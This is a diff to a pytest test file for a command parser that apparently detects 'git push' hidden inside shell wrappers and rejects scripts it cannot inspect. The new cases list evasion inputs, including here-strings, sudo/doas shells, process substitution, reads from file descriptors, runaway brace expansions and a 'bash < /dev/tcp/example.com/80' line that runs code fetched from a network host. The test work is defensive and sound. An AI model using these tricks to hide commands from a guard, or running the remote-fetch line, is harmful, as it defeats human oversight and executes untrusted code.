@@ -224,20 +224,49 @@ class TestParseCommandWrappers:
             "bash <<EOF\n\\`git push\\`\nEOF",
             "bash <<EOF\necho \\$(git push)\nEOF",
             "nohup bash < /dev/null <<< 'git push'",
+            "bash <<< 'echo $(git push)'",
+            "sudo -s 'git push'",
+            "sudo -s <<< 'git push'",
+            "doas -s <<< 'git push'",
+            "chroot / <<< 'git push'",
         ],
     )
     def test_the_script_a_shell_reads_from_a_here_string_or_heredoc_is_parsed(self, command):
         assert ("git", "push") in [s.argv for s in parse_command(command)]
 
-    @pytest.mark.parametrize("command", ["bash < script.sh", "bash 3<<< 'git push' < /dev/null"])
-    def test_a_shell_reading_a_file_runs_no_command_it_can_see(self, command):
-        assert [s.argv for s in parse_command(command)] == [("bash",)]
+    @pytest.mark.parametrize(
+        ("command", "expected"),
+        [
+            ("bash < script.sh", ("bash",)),
+            ("bash 3<<< 'git push' < /dev/null", ("bash",)),
+            ("bash ./scripts/test.sh -v", ("bash", "./scripts/test.sh", "-v")),
+            ("source .venv/bin/activate", ("source", ".venv/bin/activate")),
+        ],
+    )
+    def test_a_shell_reading_a_file_runs_no_command_it_can_see(self, command, expected):
+        assert [s.argv for s in parse_command(command)] == [expected]
 
     @pytest.mark.parametrize(
-        "command", ["echo 'git push' | sh", "exec 3<<< 'git push'; bash <&3", "bash -c 'bash' <<< 'git push'"]
+        "command",
+        [
+            "echo 'git push' | sh",
+            "exec 3<<< 'git push'; bash <&3",
+            "bash -c 'bash' <<< 'git push'",
+            "bash < <(echo 'git push')",
+            "bash <(echo 'git push')",
+            ". <(echo 'git push')",
+            'bash < "$(echo script.sh)"',
+            "echo 'git push' | bash /dev/stdin",
+            "bash /proc/self/fd/0 <<< 'git push'",
+            "bash /dev/fd/3 3<<< 'git push'",
+            "bash < /dev/tcp/example.com/80",
+            "bash <<< \"$(echo 'git push')\"",
+            "bash <<< `echo git push`",
+            "sudo -i",
+        ],
     )
-    def test_a_shell_reading_a_pipe_or_another_descriptor_fails_closed(self, command):
-        with pytest.raises(CommandParseError, match="reading its script from a pipe"):
+    def test_a_script_read_from_a_pipe_a_descriptor_or_a_commands_output_fails_closed(self, command):
+        with pytest.raises(CommandParseError, match="a script read from a pipe, a file descriptor or"):
             parse_command(command)
 
     def test_a_wrapper_it_cannot_read_fails_closed(self):
@@ -284,9 +313,17 @@ class TestParseCommandWords:
     def test_a_wrapper_is_found_past_quotes_and_its_path(self):
         assert ("git", "push") in [s.argv for s in parse_command("'/usr/bin/nohup' /usr/bin/git push")]
 
-    def test_a_brace_expansion_into_too_many_words_fails_closed(self):
+    @pytest.mark.parametrize(
+        "command",
+        [
+            "echo {1..1000000}",
+            "echo f{1..65535} f{1..65535} f{1..65535}",
+            "bash -c 'echo f{1..65535}; echo f{1..65535}; echo f{1..65535}'",
+        ],
+    )
+    def test_words_expanding_into_too_many_words_fail_closed(self, command):
         with pytest.raises(CommandParseError, match="too many words"):
-            parse_command("echo {1..100000}")
+            parse_command(command)
 
     def test_a_brace_expansion_into_thousands_of_words_is_read(self):
         assert len(parse_command("touch f{0001..2000}.txt")[0].argv) == 2001
